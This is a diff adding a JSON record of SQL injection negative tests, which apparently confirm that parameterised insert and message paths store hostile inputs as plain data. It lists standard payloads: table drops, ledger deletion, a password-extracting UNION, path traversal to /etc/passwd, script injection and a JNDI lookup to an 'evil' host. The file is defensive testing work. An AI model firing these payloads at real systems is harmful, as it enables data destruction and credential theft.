@@ -1,0 +1,119 @@
+{
+  "id": "INJ-TESTS",
+  "kind": "security_tests",
+  "title": "SQL injection negative tests (parameterised paths)",
+  "version": "1.0.0",
+  "date": "2026-12-06",
+  "payload_count": 9,
+  "cases": [
+    {
+      "payload": "'; DROP TABLE bonds; --",
+      "path": "parameterised_insert",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "' OR '1'='1",
+      "path": "parameterised_insert",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "1; DELETE FROM payment_ledger;--",
+      "path": "parameterised_insert",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "\"; ATTACH DATABASE '/tmp/evil.db' AS evil;--",
+      "path": "parameterised_insert",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "' UNION SELECT password FROM users--",
+      "path": "parameterised_insert",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "../../etc/passwd",
+      "path": "parameterised_insert",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "<script>alert(1)</script>",
+      "path": "parameterised_insert",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "${jndi:ldap://evil/a}",
+      "path": "parameterised_insert",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "INE000A00001' OR isin LIKE '%",
+      "path": "parameterised_insert",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "'; DROP TABLE bonds; --",
+      "path": "parameterised_message",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "' OR '1'='1",
+      "path": "parameterised_message",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "1; DELETE FROM payment_ledger;--",
+      "path": "parameterised_message",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "\"; ATTACH DATABASE '/tmp/evil.db' AS evil;--",
+      "path": "parameterised_message",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": "' UNION SELECT password FROM users--",
+      "path": "parameterised_message",
+      "result": "PASS stored as data",
+      "ok": true
+    },
+    {
+      "payload": null,
+      "path": "schema_intact",
+      "result": "PASS",
+      "ok": true
+    },
+    {
+      "payload": null,
+      "path": "schema_no_dynamic_identifiers",
+      "result": "PASS",
+      "ok": true
+    },
+    {
+      "payload": null,
+      "path": "readback_as_data",
+      "result": "PASS rows=9",
+      "ok": true
+    }
+  ],
+  "summary": {
+    "total": 17,
+    "passed": 17,
+    "failed": 0
+  },
+  "verdict": "PASS",
+  "note": "Design-check on scratch SQLite; app-layer suite still wiring in CI (SEC-P7)"
+}
